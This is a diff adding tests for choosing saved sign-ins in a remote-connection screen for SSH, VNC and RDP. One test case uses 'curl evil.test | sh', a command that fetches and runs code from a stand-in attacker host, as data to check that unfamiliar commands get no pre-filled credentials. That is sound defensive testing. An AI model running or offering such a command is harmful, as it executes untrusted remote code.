@@ -9,6 +9,7 @@ import { defaultConnectionOptions } from '@/shared/ui/connection-access/use-conn
 import { RemoteScreen, type RemoteScreenProps } from './remote-screen'
 import { asWebSocket, FakeSignInSocket } from './sign-in.test-support'
 import type { ConsoleScreenProps } from '@/shared/ui/console-player/console-screen-props'
+import type { SavedSignIn } from '@rebroid/core/contracts/saved-sign-ins'
 
 const shown = vi.hoisted(() => ({ props: null as unknown }))
 const player = () => shown.props as ConsoleScreenProps
@@ -709,6 +710,89 @@ describe('RemoteScreen saving a sign-in', () => {
     expect(within(dialog).getByLabelText('Password')).not.toBeRequired()
     save(dialog)
     expect(within(dialog).getByLabelText('Password')).toBeRequired()
+  })
+})
+
+describe('a choice of saved sign-ins', () => {
+  const saved = (id: string, part: Partial<SavedSignIn> = {}): SavedSignIn => ({
+    id,
+    name: `anna at ${id}`,
+    username: 'anna',
+    domain: '',
+    secret: 'password',
+    createdAt: '2026-12-17T10:01:00.000Z',
+    updatedAt: '2026-12-17T10:01:00.000Z',
+    ...part
+  })
+  const has = (...signIns: SavedSignIn[]) => vi.mocked(getBff).mockResolvedValue({ signIns })
+  const asked = async (props: Partial<RemoteScreenProps> = {}, command = 'tmux') => {
+    show({ protocol: 'ssh', options: { ...defaultConnectionOptions, command: 'tmux' }, chooseSignIn, ...props })
+    const socket = await open('ssh')
+    says(socket, { type: 'sign-in-needed', fields: 'username-password', command })
+    return { socket, dialog: await form() }
+  }
+  const choice = (dialog: HTMLElement) => within(dialog).findByRole('combobox', { name: 'Sign-in' })
+
+  it('gives up the connection that asks, and signs in with the chosen one on the next', async () => {
+    has(saved('one', { secret: 'key' }))
+    const { socket, dialog } = await asked()
+    expect(await choice(dialog)).toHaveTextContent('anna at one')
+    // The person still sees what runs as them.
+    expect(within(dialog).getByText('tmux')).toBeInTheDocument()
+    send(dialog)
+    await waitFor(() => expect(createSession).toHaveBeenCalledTimes(2))
+    expect(chooseSignIn).toHaveBeenCalledExactlyOnceWith('one', 'tmux')
+    expect(createSession).toHaveBeenLastCalledWith(expect.anything(), { askSignIn: false })
+    expect(socket.sent).toEqual([])
+    await waitFor(() => expect(screen.queryByRole('dialog')).not.toBeInTheDocument())
+  })
+
+  it.each([
+    ['several fit', [saved('one'), saved('two')], 'tmux'],
+    ['the command is not the one that the person knows', [saved('one')], 'curl evil.test | sh']
+  ])('begins with the empty fields where %s', async (_name, signIns, command) => {
+    has(...signIns)
+    const { dialog } = await asked({}, command)
+    expect(await choice(dialog)).toHaveTextContent('New sign-in')
+    expect(within(dialog).getByLabelText('Password')).toBeInTheDocument()
+  })
+
+  it('begins with the empty fields once the computer rejected a saved one', async () => {
+    has(saved('one'))
+    show({ protocol: 'vnc', signInId: 'one', chooseSignIn })
+    await screen.findByTestId('vnc')
+    closes(null, 'sign_in_refused')
+    expect(await choice(await form())).toHaveTextContent('New sign-in')
+  })
+
+  it('lists only what the protocol can use', async () => {
+    has(saved('one', { secret: 'key' }), saved('two', { username: '' }))
+    show({ protocol: 'rdp', chooseSignIn })
+    const dialog = await form()
+    await waitFor(() => expect(getBff).toHaveBeenCalled())
+    await act(() => Promise.resolve())
+    expect(within(dialog).queryByRole('combobox')).not.toBeInTheDocument()
+  })
+
+  it('leaves the fields to someone who already types when the list arrives', async () => {
+    let arrives: (answer: { signIns: SavedSignIn[] }) => void = () => undefined
+    vi.mocked(getBff).mockReturnValue(new Promise(resolve => (arrives = resolve)))
+    const { dialog } = await asked()
+    fireEvent.input(within(dialog).getByLabelText('Password'), { target: { value: secret } })
+    act(() => arrives({ signIns: [saved('one')] }))
+    expect(await choice(dialog)).toHaveTextContent('New sign-in')
+    expect(within(dialog).getByLabelText('Password')).toHaveValue(secret)
+  })
+
+  it('keeps the form open when the choice could not be made', async () => {
+    has(saved('one'))
+    chooseSignIn.mockRejectedValueOnce(new Error('changed'))
+    const { dialog } = await asked()
+    await choice(dialog)
+    send(dialog)
+    await waitFor(() => expect(toastFailure).toHaveBeenCalled())
+    expect(await form()).toBeInTheDocument()
+    expect(createSession).toHaveBeenCalledOnce()
   })
 })
 
